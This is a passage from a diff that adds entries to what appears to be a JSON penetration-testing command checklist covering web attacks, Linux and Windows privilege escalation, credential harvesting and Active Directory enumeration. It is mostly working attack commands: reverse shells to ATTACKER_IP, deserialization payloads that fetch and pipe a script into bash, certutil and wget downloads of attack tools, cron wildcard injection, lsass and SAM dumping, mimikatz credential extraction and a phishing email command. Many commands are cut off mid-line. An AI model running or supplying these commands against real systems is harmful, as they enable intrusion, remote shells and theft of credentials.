+   "searchsploit drupal"
+  ]
+ },
+ {
+  "id": "v3-web-31",
+  "phase": "Standalone: Web Attacks",
+  "title": "Joomla exploitation",
+  "cmds": [
+   "curl -s http://$IP/administrator/manifests/files/joomla.xml | grep '<version>'",
+   "joomscan -u http://$IP",
+   "searchsploit joomla"
+  ]
+ },
+ {
+  "id": "v3-web-32",
+  "phase": "Standalone: Web Attacks",
+  "title": "IIS-specific attacks",
+  "cmds": [
+   "curl http://$IP/iisstart.htm",
+   "nmap -Pn --reason --script http-iis-short-name-brute -p 80 $IP",
+   "gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/Web-Servers/IIS.txt"
+  ]
+ },
+ {
+  "id": "v3-web-33",
+  "phase": "Standalone: Web Attacks",
+  "title": "Apache-specific attacks",
+  "cmds": [
+   "curl http://$IP/server-status",
+   "curl http://$IP/server-info",
+   "curl http://$IP/.htaccess"
+  ]
+ },
+ {
+  "id": "v3-web-34",
+  "phase": "Standalone: Web Attacks",
+  "title": "Nginx-specific attacks",
+  "cmds": [
+   "curl -s http://$IP/ -v 2>&1 | grep -i 'server:\\|nginx'",
+   "curl http://$IP/static../etc/passwd",
+   "curl http://$IP/..;/admin/"
+  ]
+ },
+ {
+  "id": "v3-web-35",
+  "phase": "Standalone: Web Attacks",
+  "title": "Git repository exposure (/.git/)",
+  "cmds": [
+   "curl -s http://$IP/.git/HEAD",
+   "git-dumper http://$IP/.git/ ./git-dump",
+   "cd git-dump && git log -p | grep -i 'password\\|secret\\|key\\|token' | head -30"
+  ]
+ },
+ {
+  "id": "v3-web-36",
+  "phase": "Standalone: Web Attacks",
+  "title": "Backup & config file discovery",
+  "cmds": [
+   "gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt -x bak,old,swp,t",
+   "curl http://$IP/.env",
+   "curl http://$IP/index.php~ http://$IP/index.php.save http://$IP/.index.php.swp 2>/dev/null | head -30"
+  ]
+ },
+ {
+  "id": "v3-web-37",
+  "phase": "Standalone: Web Attacks",
+  "title": "Parameter fuzzing & hidden parameters",
+  "cmds": [
+   "arjun -u http://$IP/page.php -m GET",
+   "ffuf -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt -u 'http://$IP/page?FUZZ=test' -fs ",
+   "curl 'http://$IP/page?debug=true&admin=1&test=1'"
+  ]
+ },
+ {
+  "id": "v3-web-38",
+  "phase": "Standalone: Web Attacks",
+  "title": "GraphQL exploitation",
+  "cmds": [
+   "curl -X POST http://$IP/graphql -H 'Content-Type: application/json' -d '{\"query\":\"{__schema{types{name,fields{",
+   "curl -X POST http://$IP/graphql -H 'Content-Type: application/json' -d '{\"query\":\"{__schema{queryType{fields{n",
+   "curl -X POST http://$IP/graphql -H 'Content-Type: application/json' -d '{\"query\":\"{users{id,username,password,"
+  ]
+ },
+ {
+  "id": "v3-web-39",
+  "phase": "Standalone: Web Attacks",
+  "title": "Java deserialization — ysoserial chains deep dive",
+  "cmds": [
+   "java -jar ysoserial.jar CommonsCollections1 'id' | base64 -w0",
+   "java -jar ysoserial.jar CommonsCollections4 'curl http://ATTACKER_IP/shell.sh|bash' | base64 -w0",
+   "for chain in CommonsCollections1 CommonsCollections4 CommonsCollections7 Groovy1 Spring1; do echo \"Testing $ch"
+  ]
+ },
+ {
+  "id": "v3-web-40",
+  "phase": "Standalone: Web Attacks",
+  "title": "PHP deserialization — phpggc gadget chains",
+  "cmds": [
+   "phpggc -l",
+   "phpggc Laravel/RCE1 system 'id' -b",
+   "phpggc Monolog/RCE1 exec 'bash -c \"bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1\"' -b"
+  ]
+ },
+ {
+  "id": "v3-web-41",
+  "phase": "Standalone: Web Attacks",
+  "title": "PHP type juggling & loose comparison",
+  "cmds": [
+   "curl http://$IP/login -d 'password=240610708'",
+   "curl http://$IP/login -d 'password=QNKCDZO'",
+   "curl http://$IP/api -d 'password[]=1'"
+  ]
+ },
+ {
+  "id": "v3-web-42",
+  "phase": "Standalone: Web Attacks",
+  "title": "Prototype pollution (Node.js)",
+  "cmds": [
+   "curl -X POST http://$IP/api -H 'Content-Type: application/json' -d '{\"__proto__\":{\"admin\":true}}'",
+   "curl -X POST http://$IP/api -H 'Content-Type: application/json' -d '{\"constructor\":{\"prototype\":{\"admin\":true}",
+   "curl -X POST http://$IP/api -H 'Content-Type: application/json' -d '{\"__proto__\":{\"outputFunctionName\":\"x;proc"
+  ]
+ },
+ {
+  "id": "v3-web-43",
+  "phase": "Standalone: Web Attacks",
+  "title": "CORS misconfiguration exploitation",
+  "cmds": [
+   "curl -s -H 'Origin: http://evil.com' http://$IP/api/user -v 2>&1 | grep -i 'access-control'",
+   "curl -s -H 'Origin: null' http://$IP/api/user -v 2>&1 | grep -i 'access-control'",
+   "curl -s -H 'Origin: http://$IP.evil.com' http://$IP/api/user -v 2>&1 | grep -i 'access-control'"
+  ]
+ },
+ {
+  "id": "v3-web-44",
+  "phase": "Standalone: Web Attacks",
+  "title": "Web application firewall (WAF) bypass techniques",
+  "cmds": [
+   "curl 'http://$IP/page?id=1+UnIoN+SeLeCt+1,2,3--+-'",
+   "curl 'http://$IP/page?id=1+UN/**/ION+SEL/**/ECT+1,2,3--+-'",
+   "curl 'http://$IP/page?id=1%0aUNION%0aSELECT%0a1,2,3--+-'",
+   "curl --data-urlencode \"id=1 UNION SELECT 1,2,3-- -\" http://$IP/page"
+  ]
+ },
+ {
+  "id": "v3-sa-25",
+  "phase": "Standalone: Initial Access",
+  "title": "Searchsploit for known CVEs",
+  "cmds": [
+   "searchsploit '<service>' '<version>'",
+   "searchsploit -x '<exploit-id>'",
+   "searchsploit -m '<exploit-id>'"
+  ]
+ },
+ {
+  "id": "v3-sa-26",
+  "phase": "Standalone: Initial Access",
+  "title": "Reverse shell generation & listeners",
+  "cmds": [
+   "nc -lvnp 443",
+   "bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1",
+   "powershell -nop -c \"$c=New-Object Net.Sockets.TCPClient('ATTACKER_IP',443);$s=$c.GetStream();[byte[]]$b=0..655"
+  ]
+ },
+ {
+  "id": "v3-sa-27",
+  "phase": "Standalone: Initial Access",
+  "title": "Shell stabilisation",
+  "cmds": [
+   "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'",
+   "stty raw -echo; fg",
+   "export TERM=xterm",
+   "stty rows 40 cols 160"
+  ]
+ },
+ {
+  "id": "v3-sa-27a",
+  "phase": "Standalone: Initial Access",
+  "title": "Compile & modify public exploits",
+  "cmds": [
+   "searchsploit '<service name>' '<version>'",
+   "searchsploit -x '<EXPLOIT_ID>'",
+   "searchsploit -m '<EXPLOIT_ID>'",
+   "gcc exploit.c -o exploit -lpthread"
+  ]
+ },
+ {
+  "id": "v3-sa-27b",
+  "phase": "Standalone: Initial Access",
+  "title": "Client-side attacks",
+  "cmds": [
+   "python3 -c \"import base64; cmd='powershell -nop -c \\\"IEX(New-Object Net.WebClient).DownloadString(\\'http://ATT",
+   "python3 -c \"print('<script>new ActiveXObject(\\\"WScript.Shell\\\").Run(\\\"powershell -e <BASE64>\\\");</script>')\" >",
+   "swaks --to victim@$IP --from attacker@evil.com --header 'Subject: Important' --body 'See attached' --attach ev"
+  ]
+ },
+ {
+  "id": "v3-sa-28",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Run LinPEAS / linux-smart-enumeration",
+  "cmds": [
+   "echo '=== SUDO ===' && sudo -l 2>/dev/null; echo '=== SUID ===' && find / -perm -4000 -type f 2>/dev/null; ech",
+   "python3 -m http.server 80",
+   "wget http://ATTACKER_IP/linpeas.sh -O /tmp/linpeas.sh && chmod +x /tmp/linpeas.sh && /tmp/linpeas.sh | tee /tm"
+  ]
+ },
+ {
+  "id": "v3-sa-29",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "SUID / SGID binaries",
+  "cmds": [
+   "find / -perm -4000 -type f 2>/dev/null",
+   "find / -perm -2000 -type f 2>/dev/null"
+  ]
+ },
+ {
+  "id": "v3-sa-30",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Sudo permissions",
+  "cmds": [
+   "sudo -l"
+  ]
+ },
+ {
+  "id": "v3-sa-31",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Cron jobs & scheduled tasks",
+  "cmds": [
+   "cat /etc/crontab",
+   "ls -la /etc/cron.*",
+   "crontab -l",
+   "find / -writable -path '*/cron*' 2>/dev/null"
+  ]
+ },
+ {
+  "id": "v3-sa-32",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Writable files, PATH hijacking & /etc/passwd",
+  "cmds": [
+   "ls -la /etc/passwd",
+   "echo $PATH",
+   "find / -writable -type f 2>/dev/null | grep -v proc"
+  ]
+ },
+ {
+  "id": "v3-sa-33",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Capabilities, kernel exploits & LD_PRELOAD",
+  "cmds": [
+   "getcap -r / 2>/dev/null",
+   "uname -a",
+   "cat /etc/os-release"
+  ]
+ },
+ {
+  "id": "v3-sa-34",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "NFS no_root_squash & Docker/LXD escape",
+  "cmds": [
+   "cat /etc/exports",
+   "id | grep -E 'docker|lxd|lxc'"
+  ]
+ },
+ {
+  "id": "v3-sa-35",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Password hunting & credential reuse",
+  "cmds": [
+   "cat ~/.bash_history",
+   "env | grep -iE 'pass|pwd|key|secret|token'",
+   "grep -rn --color=auto -i 'password\\|passwd\\|pwd\\|secret\\|api_key\\|token\\|credential' /var/www/ /opt/ /home/ /e",
+   "find / \\( -name '*.conf' -o -name '*.config' -o -name '*.cfg' -o -name '*.ini' -o -name '*.env' -o -name '*.ba"
+  ]
+ },
+ {
+  "id": "v3-sa-36",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Internal services & port forwarding",
+  "cmds": [
+   "ss -tulnp",
+   "ssh -L 8080:127.0.0.1:8080 user@$IP"
+  ]
+ },
+ {
+  "id": "v3-sa-36a",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Wildcard injection (cron + tar/rsync)",
+  "cmds": [
+   "echo 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' > /path/rev.sh && chmod +x /path/rev.sh",
+   "echo '' > '/path/--checkpoint=1'",
+   "echo '' > '/path/--checkpoint-action=exec=sh rev.sh'"
+  ]
+ },
+ {
+  "id": "v3-sa-36b",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "pspy — monitor processes without root",
+  "cmds": [
+   "wget http://ATTACKER_IP/pspy64 -O /tmp/pspy && chmod +x /tmp/pspy && /tmp/pspy"
+  ]
+ },
+ {
+  "id": "v3-sa-36c",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Shared library hijacking",
+  "cmds": [
+   "ldd /usr/local/bin/vulnerable-binary",
+   "strace /usr/local/bin/vulnerable-binary 2>&1 | grep -i 'open.*no such file'",
+   "readelf -d /usr/local/bin/vulnerable-binary | grep RUNPATH"
+  ]
+ },
+ {
+  "id": "v3-sa-36d",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Systemd timer & service abuse",
+  "cmds": [
+   "systemctl list-timers --all",
+   "systemctl cat <timer-name>.service",
+   "find / -writable -name '*.service' 2>/dev/null"
+  ]
+ },
+ {
+  "id": "v3-sa-36e",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Python library hijacking",
+  "cmds": [
+   "python3 -c 'import sys; print(\"\\n\".join(sys.path))'",
+   "find / -writable -name '*.py' 2>/dev/null | grep -v proc"
+  ]
+ },
+ {
+  "id": "v3-sa-36f",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "MySQL running as root — UDF exploitation",
+  "cmds": [
+   "mysql -u root -p -e \"SELECT @@plugin_dir;\"",
+   "mysql -u root -p -e \"SELECT * FROM mysql.func;\""
+  ]
+ },
+ {
+  "id": "v3-lpe-0",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Linux situational awareness — run FIRST",
+  "cmds": [
+   "id && whoami && groups",
+   "uname -a && cat /etc/os-release",
+   "ps auxww | grep -v '\\[' | head -40",
+   "ss -tulnp 2>/dev/null || netstat -tulnp 2>/dev/null"
+  ]
+ },
+ {
+  "id": "v3-lpe-1",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "GTFOBins sudo exploitation — common binaries",
+  "cmds": [
+   "sudo vim -c ':!sh'",
+   "sudo find / -exec /bin/sh \\; -quit"
+  ]
+ },
+ {
+  "id": "v3-lpe-2",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "SUID exploitation by binary name",
+  "cmds": [
+   "/bin/bash -p",
+   "find / -exec /bin/sh -p \\; -quit"
+  ]
+ },
+ {
+  "id": "v3-lpe-3",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Capabilities deep exploitation",
+  "cmds": [
+   "getcap -r / 2>/dev/null"
+  ]
+ },
+ {
+  "id": "v3-lpe-4",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Kernel exploits by version",
+  "cmds": [
+   "uname -r",
+   "searchsploit linux kernel $(uname -r | cut -d'-' -f1) privilege escalation"
+  ]
+ },
+ {
+  "id": "v3-lpe-5",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Cron wildcard injection — deep exploitation",
+  "cmds": [
+   "echo 'cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' > /writeable/dir/shell.sh && chmod +x /writeable/d",
+   "echo '' > '/writeable/dir/--checkpoint=1'",
+   "echo '' > '/writeable/dir/--checkpoint-action=exec=sh shell.sh'",
+   "watch -n 5 'ls -la /tmp/rootbash 2>/dev/null'"
+  ]
+ },
+ {
+  "id": "v3-lpe-6",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Python/Ruby library hijacking",
+  "cmds": [
+   "python3 -c 'import sys; print(\"\\n\".join(sys.path))'",
+   "find / -name '*.py' -user root -exec grep -l 'import' {} \\; 2>/dev/null | head -20"
+  ]
+ },
+ {
+  "id": "v3-lpe-7",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "/etc/passwd & /etc/shadow direct attacks",
+  "cmds": [
+   "ls -la /etc/passwd /etc/shadow"
+  ]
+ },
+ {
+  "id": "v3-lpe-8",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Docker.sock exploitation",
+  "cmds": [
+   "ls -la /var/run/docker.sock",
+   "docker images"
+  ]
+ },
+ {
+  "id": "v3-lpe-9",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Disk group & adm group exploitation",
+  "cmds": [
+   "id | grep -oE '(disk|adm)'"
+  ]
+ },
+ {
+  "id": "v3-lpe-10",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Fail2ban exploitation",
+  "cmds": [
+   "find /etc/fail2ban/ -writable 2>/dev/null",
+   "cat /etc/fail2ban/action.d/iptables-multiport.conf"
+  ]
+ },
+ {
+  "id": "v3-lpe-11",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Logrotate exploitation (logrotten)",
+  "cmds": [
+   "cat /etc/logrotate.conf && ls /etc/logrotate.d/",
+   "gcc -o logrotten logrotten.c",
+   "echo 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' > /tmp/payload",
+   "./logrotten -p /tmp/payload /var/log/target.log"
+  ]
+ },
+ {
+  "id": "v3-lpe-12",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Snap package exploitation (dirty_sock)",
+  "cmds": [
+   "snap version && systemctl status snapd",
+   "ls -la /run/snapd.socket"
+  ]
+ },
+ {
+  "id": "v3-sa-37",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Run WinPEAS / PowerUp / Seatbelt",
+  "cmds": [
+   "whoami /all & systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\" & netstat -ano | findstr LISTENING & sc que",
+   "certutil -urlcache -f http://ATTACKER_IP/winPEASx64.exe C:\\Windows\\Temp\\winpeas.exe",
+   "C:\\Windows\\Temp\\winpeas.exe"
+  ]
+ },
+ {
+  "id": "v3-sa-38",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Service misconfigurations",
+  "cmds": [
+   "accesschk.exe -uwcqv \"Authenticated Users\" * /accepteula",
+   "sc qc <ServiceName>",
+   "icacls \"C:\\Program Files\\VulnService\\service.exe\""
+  ]
+ },
+ {
+  "id": "v3-sa-39",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Token & privilege abuse (Potatoes)",
+  "cmds": [
+   "whoami /priv",
+   "certutil -urlcache -f http://ATTACKER_IP/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
+   "C:\\Windows\\Temp\\ps.exe -i -c \"C:\\Windows\\Temp\\rev.exe\""
+  ]
+ },
+ {
+  "id": "v3-sa-40",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Scheduled tasks & startup programs",
+  "cmds": [
+   "schtasks /query /fo LIST /v | findstr /i \"task run author next\"",
+   "icacls \"C:\\path\\to\\scheduled\\script.bat\""
+  ]
+ },
+ {
+  "id": "v3-sa-41",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Password hunting on Windows",
+  "cmds": [
+   "dir /s /b C:\\Users\\*.txt C:\\Users\\*.ini C:\\Users\\*.xml C:\\Users\\*.config C:\\inetpub\\*.config C:\\*.bak 2>nul | ",
+   "type C:\\unattend.xml 2>nul & type C:\\Windows\\Panther\\Unattend.xml 2>nul & type C:\\Windows\\Panther\\unattend\\Una",
+   "reg query HKLM /f password /t REG_SZ /s 2>nul | findstr /i \"password\" & reg query HKCU /f password /t REG_SZ /"
+  ]
+ },
+ {
+  "id": "v3-sa-42",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "AlwaysInstallElevated & UAC bypass",
+  "cmds": [
+   "reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+   "reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+   "msiexec /quiet /qn /i evil.msi"
+  ]
+ },
+ {
+  "id": "v3-sa-42a",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "DLL hijacking",
+  "cmds": [
+   "icacls \"C:\\Program Files\\VulnApp\\\"",
+   "x86_64-w64-mingw32-gcc -shared -o evil.dll dll.c",
+   "copy evil.dll \"C:\\Program Files\\VulnApp\\missing.dll\"",
+   "sc stop <ServiceName> && sc start <ServiceName>"
+  ]
+ },
+ {
+  "id": "v3-sa-42b",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Privileged group abuse",
+  "cmds": [
+   "whoami /groups",
+   "net localgroup \"Backup Operators\"",
+   "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak"
+  ]
+ },
+ {
+  "id": "v3-sa-42c",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Windows kernel exploits",
+  "cmds": [
+   "systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\" /C:\"System Type\"",
+   "wmic qfe list brief"
+  ]
+ },
+ {
+  "id": "v3-sa-42d",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Internal services & port forwarding (Windows)",
+  "cmds": [
+   "netstat -ano | findstr LISTENING",
+   "netstat -ano | findstr 127.0.0.1",
+   "certutil -urlcache -f http://ATTACKER_IP/chisel.exe C:\\Windows\\Temp\\chisel.exe",
+   "C:\\Windows\\Temp\\chisel.exe client ATTACKER_IP:8000 R:8888:127.0.0.1:8888"
+  ]
+ },
+ {
+  "id": "v3-wpe-0",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Windows situational awareness",
+  "cmds": [
+   "whoami /all",
+   "systeminfo",
+   "net user && net localgroup administrators",
+   "tasklist /svc && netstat -ano"
+  ]
+ },
+ {
+  "id": "v3-wpe-1",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "SeBackupPrivilege exploitation",
+  "cmds": [
+   "whoami /priv | findstr /i backup",
+   "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak",
+   "impacket-secretsdump -sam sam.bak -system sys.bak LOCAL"
+  ]
+ },
+ {
+  "id": "v3-wpe-2",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "SeDebugPrivilege exploitation",
+  "cmds": [
+   "whoami /priv | findstr /i debug",
+   "procdump.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp",
+   "pypykatz lsa minidump lsass.dmp"
+  ]
+ },
+ {
+  "id": "v3-wpe-3",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "SeLoadDriverPrivilege — load vulnerable driver",
+  "cmds": [
+   "whoami /priv | findstr /i \"LoadDriver\"",
+   "certutil -urlcache -f http://ATTACKER_IP/Capcom.sys C:\\Windows\\Temp\\Capcom.sys",
+   "ExploitCapcom.exe"
+  ]
+ },
+ {
+  "id": "v3-wpe-4",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "HiveNightmare / SeriousSAM (CVE-2021-36934)",
+  "cmds": [
+   "icacls C:\\Windows\\System32\\config\\SAM",
+   "copy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy1\\Windows\\System32\\config\\SAM C:\\Windows\\Temp\\sam",
+   "copy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy1\\Windows\\System32\\config\\SYSTEM C:\\Windows\\Temp\\system",
+   "impacket-secretsdump -sam sam -system system LOCAL"
+  ]
+ },
+ {
+  "id": "v3-wpe-5",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "PrintNightmare local privilege escalation",
+  "cmds": [
+   "powershell Get-Service Spooler | Select-Object Status",
+   "certutil -urlcache -f http://ATTACKER_IP/CVE-2021-1675.ps1 C:\\Windows\\Temp\\pn.ps1",
+   "Import-Module C:\\Windows\\Temp\\pn.ps1; Invoke-Nightmare -NewUser 'hacker' -NewPassword 'Password123!' -DriverNa"
+  ]
+ },
+ {
+  "id": "v3-wpe-6",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Potato variants — which one to use",
+  "cmds": [
+   "whoami /priv | findstr /i \"Impersonate\"",
+   "PrintSpoofer64.exe -i -c cmd"
+  ]
+ },
+ {
+  "id": "v3-wpe-7",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "DPAPI credential decryption",
+  "cmds": [
+   "mimikatz.exe \"privilege::debug\" \"dpapi::cred /in:C:\\Users\\user\\AppData\\Roaming\\Microsoft\\Credentials\\*\" \"exit\"",
+   "mimikatz.exe \"privilege::debug\" \"sekurlsa::dpapi\" \"exit\"",
+   "SharpDPAPI.exe credentials /server:$IP"
+  ]
+ },
+ {
+  "id": "v3-wpe-8",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "WiFi and browser credential extraction",
+  "cmds": [
+   "netsh wlan show profiles",
+   "for /f \"tokens=2 delims=:\" %a in ('netsh wlan show profiles ^| findstr /i \"Profile\"') do @netsh wlan show prof",
+   "certutil -urlcache -f http://ATTACKER_IP/LaZagne.exe C:\\Windows\\Temp\\laz.exe && C:\\Windows\\Temp\\laz.exe all"
+  ]
+ },
+ {
+  "id": "v3-wpe-9",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "SAM/SYSTEM dump methods (multiple techniques)",
+  "cmds": [
+   "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak",
+   "impacket-secretsdump -sam sam.bak -system sys.bak LOCAL"
+  ]
+ },
+ {
+  "id": "v3-wpe-10",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Unquoted service path exploitation (detailed)",
+  "cmds": [
+   "wmic service get name,displayname,pathname,startmode | findstr /i \"auto\" | findstr /i /v \"c:\\windows\"",
+   "sc qc <ServiceName>",
+   "icacls \"C:\\Program Files\\Vuln Service\""
+  ]
+ },
+ {
+  "id": "v3-wpe-11",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Registry autorun exploitation",
+  "cmds": [
+   "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+   "icacls \"C:\\path\\to\\autorun\\binary.exe\"",
+   "copy C:\\Windows\\Temp\\rev.exe \"C:\\path\\to\\autorun\\binary.exe\""
+  ]
+ },
+ {
+  "id": "v3-wpe-12",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Internal services on localhost",
+  "cmds": [
+   "netstat -ano | findstr \"LISTENING\" | findstr \"127.0.0.1\"",
+   "netstat -ano | findstr \":8080 :8443 :3000 :5000 :9090\"",
+   "curl http://127.0.0.1:8080/ -v"
+  ]
+ },
+ {
+  "id": "v3-wpe-13",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Windows Exploit Suggester & kernel exploits",
+  "cmds": [
+   "systeminfo > sysinfo.txt",
+   "python3 windows-exploit-suggester.py --database 2024-01-01-mssb.xlsx --systeminfo sysinfo.txt",
+   "wmic qfe list brief"
+  ]
+ },
+ {
+  "id": "v3-sa-postwin-standalone",
+  "phase": "Standalone: Windows Post-Exploitation",
+  "title": "Windows post-exploit — dump local creds & check for AD",
+  "cmds": [
+   "impacket-secretsdump ./user:'password'@$IP",
+   "cmdkey /list",
+   "systeminfo | findstr /i \"domain\"",
+   "type C:\\Users\\Administrator\\Desktop\\proof.txt"
+  ]
+ },
+ {
+  "id": "v3-sa-postlinux",
+  "phase": "Standalone: Linux Post-Exploitation",
+  "title": "Linux post-exploit — harvest creds & pivot",
+  "cmds": [
+   "cat /etc/shadow",
+   "unshadow /etc/passwd /etc/shadow > unshadowed.txt && john unshadowed.txt --wordlist=/usr/share/wordlists/rocky",
+   "find / -name 'id_rsa' -o -name 'id_ed25519' -o -name 'id_ecdsa' 2>/dev/null",
+   "cat /home/*/.bash_history 2>/dev/null | grep -i 'pass\\|ssh\\|mysql\\|sudo'"
+  ]
+ },
+ {
+  "id": "v3-sa-43",
+  "phase": "Reference: Proof & Loot",
+  "title": "Capture proof flags",
+  "cmds": [
+   "cat /root/proof.txt && whoami && hostname && ip addr show",
+   "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig"
+  ]
+ },
+ {
+  "id": "v3-sa-44",
+  "phase": "Reference: Proof & Loot",
+  "title": "Harvest credentials for reuse",
+  "cmds": [
+   "cat /etc/shadow",
+   "reg save HKLM\\SAM sam.bak && reg save HKLM\\SYSTEM system.bak",
+   "impacket-secretsdump -sam sam.bak -system system.bak LOCAL"
+  ]
+ },
+ {
+  "id": "v3-sa-45",
+  "phase": "Reference: Proof & Loot",
+  "title": "Post-exploitation network enumeration",
+  "cmds": [
+   "ip addr && ip route && arp -a",
+   "ipconfig /all && route print && arp -a",
+   "ss -tulnp || netstat -tulnp"
+  ]
+ },
+ {
+  "id": "v3-ad-identify",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Fingerprint the assigned hosts",
+  "cmds": [
+   "nmap -p88,135,139,389,445,464,636,3268,3389,5985 -sV -Pn $IP",
+   "sudo nmap -p- --min-rate 4000 -Pn $IP -oN nmap-full-$IP.txt"
+  ]
+ },
+ {
+  "id": "v4-ad-02-dc",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Identify the domain and the domain controller",
+  "cmds": [
+   "nxc smb $IP"
+  ]
+ },
+ {
+  "id": "v3-ade-0",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Resolve names and sync time",
+  "cmds": [
+   "echo \"$DC_IP  $DC_HOST.domain.local domain.local $DC_HOST\" | sudo tee -a /etc/hosts",
+   "sudo timedatectl set-ntp off && sudo net time set -S $DC_IP && date"
+  ]
+ },
+ {
+  "id": "v3-ad-0",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Validate the starting credential",
+  "cmds": [
+   "nxc smb $DC_IP -u user -p 'password' -d domain.local"
+  ]
+ },
+ {
+  "id": "v4-ad-05-hosts",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Authenticated host and service enumeration",
+  "cmds": [
+   "nxc smb $IP -u user -p 'password' -d domain.local",
+   "nxc_plus -t $IP -u user -p 'password' -d domain.local"
+  ]
+ },
+ {
+  "id": "v3-ade-5",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "SMB shares and accessible resources",
+  "cmds": [
+   "nxc smb $IP -u user -p 'password' -d domain.local --shares",
+   "nxc smb $IP -u user -p 'password' -d domain.local -M spider_plus"
+  ]
+ },
+ {
+  "id": "v3-ad-2",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "LDAP: users, groups, computers and account properties",
+  "cmds": [
+   "nxc ldap $DC_IP -u user -p 'password' -d domain.local --users",
+   "nxc ldap $DC_IP -u user -p 'password' -d domain.local -M get-desc-users",
+   "nxc ldap $DC_IP -u user -p 'password' -d domain.local --password-not-required --trusted-for-delegation"
+  ]
+ },
+ {
+  "id": "v3-ade-6",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "Kerberos account and service configuration",
+  "cmds": [
+   "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP",
+   "nxc ldap $DC_IP -u user -p 'password' -d domain.local --users-export users.txt",
+   "impacket-GetNPUsers domain.local/ -usersfile users.txt -dc-ip $DC_IP -no-pass"
+  ]
+ },
+ {
+  "id": "v3-ad-1",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "title": "BloodHound collection and relationship analysis",
+  "cmds": [
